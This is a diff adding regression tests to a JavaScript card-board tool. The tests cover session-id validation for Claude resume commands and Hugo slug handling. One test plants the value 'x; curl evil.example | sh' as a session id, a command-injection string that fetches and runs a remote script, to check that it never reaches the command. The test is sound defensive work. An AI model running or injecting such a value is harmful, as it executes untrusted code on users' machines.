@@ -6,7 +6,7 @@ import { existsSync, readdirSync, readFileSync, writeFileSync } from 'node:fs';
 import path from 'node:path';
 import yaml from 'js-yaml';
 import { openBoard } from '../lib/cards.mjs';
-import { BASIC, makeBoard, writeCard } from './fixture.mjs';
+import { BASIC, buildHtml, columns, makeBoard, writeCard } from './fixture.mjs';
 
 const TODAY = '2026-11-14';
 const fresh = (spec = {}) => {
@@ -563,4 +563,32 @@ test('brief: a note exactly as long as the cut is given whole, with no ellipsis'
   assert.match(board.brief(), new RegExp(`notes: ${note}$`, 'm'));
   writeCard(root, { slug: 'exact', title: 'Exact', status: 'idea', created: TODAY, body: `${note}y\n` });
   assert.match(board.brief(), new RegExp(`notes: ${note}…$`, 'm'), 'one more character is cut');
+});
+
+// --- Gaps the pre-release security review found (2026-12-07) -------------------------------------------------------
+
+test('Open never runs a session id a card file made up: only real Claude session ids reach the command', () => {
+  const root = makeBoard({ cards: [] });
+  const SHELL = 'x; curl evil.example | sh';
+  writeCard(root, { slug: 'hostile', title: 'Hostile', status: 'doing', created: '2026-11-01', sessions: [{ id: SHELL, date: '2026-12-01' }] });
+  writeCard(root, { slug: 'mixed', title: 'Mixed', status: 'doing', created: '2026-11-01',
+    sessions: [{ id: '11111111-aaaa-4aaa-8aaa-111111111111', date: '2026-11-06' }, { id: SHELL, date: '2026-12-01' }, { id: 7, date: 3 }] });
+  const board = openBoard(root);
+  assert.equal(board.openCommand('hostile'), 'claude "/card hostile"', 'no session of its own it can resume');
+  assert.equal(board.openCommand('mixed'), 'claude --resume 11111111-aaaa-4aaa-8aaa-111111111111', 'the latest real one');
+  assert.throws(() => board.openCommand('mixed', SHELL), /isn't on/);
+});
+
+test('a card titled Index gets a slug Hugo doesn\'t read as the folder\'s own page, so the board still draws every card', () => {
+  const root = makeBoard({ cards: [{ slug: 'a', title: 'A', status: 'idea', created: '2026-11-01' }] });
+  const board = openBoard(root);
+  const slug = board.create('Index');
+  assert.notEqual(slug, 'index');
+  assert.equal(board.title(slug), 'Index');
+  assert.equal(board.create('index'), `${slug.replace(/-\d+$/, '')}-3`);
+  assert.deepEqual(Object.values(columns(buildHtml(root))).flatMap((c) => c.cards.map((x) => x.slug)).sort(), ['a', slug, `${slug.replace(/-\d+$/, '')}-3`].sort());
+  assert.deepEqual(board.check().map((p) => p.file), []);
+  writeCard(root, { slug: 'index', title: 'By hand', status: 'idea', created: '2026-11-01' });
+  assert.match(board.check().find((p) => p.file === 'index.md').problem, /Hugo/);
+  assert.equal((buildHtml(root).match(/<article/g) ?? []).length, 3, 'and the board draws the others');
 });
